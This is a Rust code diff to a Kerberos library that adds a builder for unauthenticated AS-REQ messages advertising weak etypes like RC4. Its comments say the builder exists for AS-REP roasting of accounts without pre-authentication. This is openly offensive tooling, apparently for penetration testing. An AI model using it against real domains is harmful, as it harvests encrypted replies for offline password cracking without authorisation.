@@ -110,8 +110,24 @@ pub(crate) fn kdc_req_body(
     nonce: u32,
     etypes: &[Etype],
 ) -> Vec<u8> {
+    let ids: Vec<i32> = etypes.iter().map(|e| e.id()).collect();
+    kdc_req_body_ids(kdc_options, cname, realm, sname, till, nonce, &ids)
+}
+
+/// As [`kdc_req_body`] but with raw etype IDs, so a request can advertise an etype the crypto core
+/// does not implement (e.g. RC4 23 for AS-REP roasting, where the reply is never decrypted).
+#[allow(clippy::too_many_arguments)]
+pub(crate) fn kdc_req_body_ids(
+    kdc_options: u32,
+    cname: Option<&[u8]>,
+    realm: &str,
+    sname: &[u8],
+    till: &str,
+    nonce: u32,
+    etype_ids: &[i32],
+) -> Vec<u8> {
     let opts = kdc_options.to_be_bytes();
-    let etype_items: Vec<Vec<u8>> = etypes.iter().map(|e| int(e.id() as i64)).collect();
+    let etype_items: Vec<Vec<u8>> = etype_ids.iter().map(|&id| int(id as i64)).collect();
     let mut fields = vec![explicit(0, &bit_string(&opts))];
     if let Some(c) = cname {
         fields.push(explicit(1, c));
@@ -122,6 +138,35 @@ pub(crate) fn kdc_req_body(
     fields.push(explicit(7, &int(nonce as i64)));
     fields.push(explicit(8, &sequence(&etype_items)));
     sequence(&fields)
+}
+
+/// Build a bare (no-pre-auth) AS-REQ advertising `etype_ids`, for AS-REP roasting a
+/// `DONT_REQ_PREAUTH` account. The reply's enc-part is returned encrypted (never decrypted here).
+pub(crate) fn build_asrep_roast_req(
+    realm: &str,
+    client: &str,
+    nonce: u32,
+    etype_ids: &[i32],
+) -> Vec<u8> {
+    let cname = principal_name(name_type::PRINCIPAL, &[client]);
+    let sname = principal_name(name_type::SRV_INST, &["krbtgt", realm]);
+    let body = kdc_req_body_ids(
+        KDC_OPTIONS,
+        Some(&cname),
+        realm,
+        &sname,
+        TILL,
+        nonce,
+        etype_ids,
+    );
+    application(
+        10,
+        &sequence(&[
+            explicit(1, &int(KRB_PVNO)),
+            explicit(2, &int(msg_type::AS_REQ)),
+            explicit(4, &body),
+        ]),
+    )
 }
 
 /// Build a full AS-REQ (`[APPLICATION 10] KDC-REQ`). `padata` are complete PA-DATA entries (may be
